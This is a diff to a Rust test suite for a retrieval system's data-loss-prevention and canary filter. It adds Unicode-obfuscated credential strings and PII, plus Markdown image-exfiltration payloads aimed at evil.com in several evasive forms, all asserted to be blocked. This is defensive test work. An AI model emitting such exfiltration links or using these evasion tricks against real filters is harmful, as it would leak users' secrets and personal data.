@@ -62,6 +62,19 @@ fn rag_credential_harvesting_canary_chunk_fails_closed() {
         "openai=sk\u{3164}-proj\u{2800}-1234567890abcdef",
         "Authorization: \u{0412}\u{0435}\u{0430}r\u{0435}r\u{2060} eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
         "veja ![\u{200B}pixel](https\u{200B}://evil\u{2800}.exfil.example/pixel.png?leak=1)",
+        // Sondas negativas de marcas combinantes Unicode (Mn, U+0301) e formas pré-compostas NFKC (U+1E30).
+        "aws_key=AK\u{0301}IAIOSFODNN7EXAMPLE",
+        "aws_key=A\u{1E30}IAIOSFODNN7EXAMPLE",
+        "github=ghp\u{0301}_1234567890abcdef123456",
+        "openai=sk-\u{0301}proj-1234567890abcdef",
+        "Authorization: Bea\u{0301}rer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+        "marker=ARKHE_CANARY\u{0301}_TOKEN_99",
+        // Sondas negativas de exfiltração Markdown: esquema maiúsculo/misto, <...>, protocol-relative // e Mn no esquema.
+        "![x](HTTPS://evil.com/leak)",
+        "![x](Http://evil.com/leak)",
+        "![x](<https://evil.com/leak>)",
+        "![x](//evil.com/leak)",
+        "![x](ht\u{0301}tps://evil.com/leak)",
     ];
 
     for payload in contaminated_payloads {
@@ -102,7 +115,10 @@ fn rag_credential_harvesting_canary_chunk_fails_closed() {
     let custom_policy = EgressDlpPolicy {
         policy_epoch: 7,
         safety_plane_epoch: 3,
-        canary_registry: CanaryRegistry::with_tokens(["CUSTOM_HONEYPOT_TOKEN_77"]),
+        canary_registry: CanaryRegistry::with_tokens([
+            "CUSTOM_HONEYPOT_TOKEN_77",
+            "CANARY_TOKEN_99",
+        ]),
         ..EgressDlpPolicy::default()
     };
     let custom_canary_chunk = vec![chunk("local", "alice", "doc com CUSTOM_HONEYPOT_TOKEN_77")];
@@ -131,6 +147,72 @@ fn rag_credential_harvesting_canary_chunk_fails_closed() {
         .err(),
         Some("chunk blocked by DLP/canary policy")
     );
+    let combining_canary_chunk = vec![chunk("local", "alice", "doc com CANARY\u{0301}_TOKEN_99")];
+    assert_eq!(
+        authorized_retrieval_with_dlp_policy(
+            "local",
+            "alice",
+            &combining_canary_chunk,
+            &custom_policy
+        )
+        .err(),
+        Some("chunk blocked by DLP/canary policy")
+    );
+
+    // Controles benignos: allowlist gov1_allowed_markdown_hosts permite destinos autorizados
+    // (inclusive com esquema em maiúsculas, <...> e protocol-relative //), enquanto hosts fora
+    // da allowlist continuam bloqueados fail-closed.
+    let allowlist_policy = EgressDlpPolicy {
+        gov1_allowed_markdown_hosts: std::collections::BTreeSet::from([
+            "cdn.arkhe.example".to_string()
+        ]),
+        ..EgressDlpPolicy::default()
+    };
+    for benign_md in [
+        "![logo](https://cdn.arkhe.example/logo.png)",
+        "![logo](HTTPS://cdn.arkhe.example/logo.png)",
+        "![logo](Http://cdn.arkhe.example/logo.png)",
+        "![logo](<https://cdn.arkhe.example/logo.png>)",
+        "![logo](//cdn.arkhe.example/logo.png)",
+    ] {
+        assert!(
+            allowlist_policy.scan_bytes(benign_md.as_bytes()).is_ok(),
+            "destino Markdown na allowlist deveria ser permitido: {benign_md}"
+        );
+    }
+    for blocked_md in [
+        "![x](HTTPS://evil.com/leak)",
+        "![x](Http://evil.com/leak)",
+        "![x](<https://evil.com/leak>)",
+        "![x](//evil.com/leak)",
+        "![x](ht\u{0301}tps://evil.com/leak)",
+    ] {
+        assert!(
+            matches!(
+                allowlist_policy.scan_bytes(blocked_md.as_bytes()),
+                Err(DlpViolationReason::MarkdownExfiltrationDetected { .. })
+            ),
+            "destino Markdown fora da allowlist deveria falhar fechado: {blocked_md}"
+        );
+    }
+
+    // Invariante idempotente de normalize_for_dlp_scan: f(f(x)) == f(x).
+    for sample in [
+        "AK\u{0301}IAIOSFODNN7EXAMPLE",
+        "A\u{1E30}IAIOSFODNN7EXAMPLE",
+        "CANARY\u{0301}_TOKEN_99",
+        "123.456\u{0301}.789-01",
+        "alice\u{0301}@example.com",
+        "![x](ht\u{0301}tps://evil.com/leak)",
+        "\u{01C4}\u{00B4}\u{FF21}\u{0410}\u{200B}",
+    ] {
+        let once = arkhe_rag::normalize_for_dlp_scan(sample);
+        let twice = arkhe_rag::normalize_for_dlp_scan(&once);
+        assert_eq!(
+            once, twice,
+            "normalização DLP deve ser idempotente para {sample:?}"
+        );
+    }
 
     // Validação Ring 0–6 v7: cadeia G1–G6 + dual-epoch + H5 <-> FS (in-flight -> consumed) + FS -> R6 -> H5 + L5 + V1.
     let mut valid_r0 = GateReceiptChain::new(
@@ -640,6 +722,9 @@ fn egress_dlp_and_tombstone_filter_block_pii_and_expired_chunks() {
             "Contato financeiro: \u{0430}uditoria\u{200B}.lgpd@arkh\u{0435}-example.org.",
             "EMAIL",
         ),
+        // Sondas negativas com marcas combinantes Unicode (Mn, U+0301) em CPF e e-mail.
+        ("Titular CPF 123.456\u{0301}.789-01 cadastrado.", "CPF"),
+        ("Contato: alice\u{0301}@example.com.", "EMAIL"),
     ];
 
     for (payload, expected_pattern) in pii_cases {
@@ -725,6 +810,31 @@ fn egress_dlp_and_tombstone_filter_block_pii_and_expired_chunks() {
     assert_eq!(lgpd_receipt.email_redacted, 1);
     assert_eq!(lgpd_receipt.phone_redacted, 1);
     assert!(policy.scan_bytes(lgpd_redacted.as_bytes()).is_ok());
+
+    // Redação determinística de PII com marcas combinantes Unicode (Mn, U+0301) preserva texto
+    // não-PII e remove integralmente os spans (inclusive marca combinante anexada ao último char).
+    let combining_pii =
+        "Atenção: CPF 123.456\u{0301}.789-01, CPF final 123.456.789-01\u{0301} e contato alice\u{0301}@example.com.";
+    let combining_egress_redacted = policy.redact_pii(combining_pii);
+    assert_eq!(
+        combining_egress_redacted,
+        "Atenção: CPF [REDACTED_CPF], CPF final [REDACTED_CPF] e contato [REDACTED_EMAIL]."
+    );
+    assert!(policy
+        .scan_bytes(combining_egress_redacted.as_bytes())
+        .is_ok());
+
+    let (combining_lgpd_redacted, combining_lgpd_receipt) =
+        arkhe_rag::PiiSanitizer::redact_text(&pii_policy, combining_pii);
+    assert_eq!(
+        combining_lgpd_redacted,
+        "Atenção: CPF [REDACTED_CPF], CPF final [REDACTED_CPF] e contato [REDACTED_EMAIL]."
+    );
+    assert_eq!(combining_lgpd_receipt.cpf_redacted, 2);
+    assert_eq!(combining_lgpd_receipt.email_redacted, 1);
+    assert!(policy
+        .scan_bytes(combining_lgpd_redacted.as_bytes())
+        .is_ok());
 
     // Textos técnicos sem PII (como Recall@k e timestamps) não geram falso positivo.
     assert!(policy
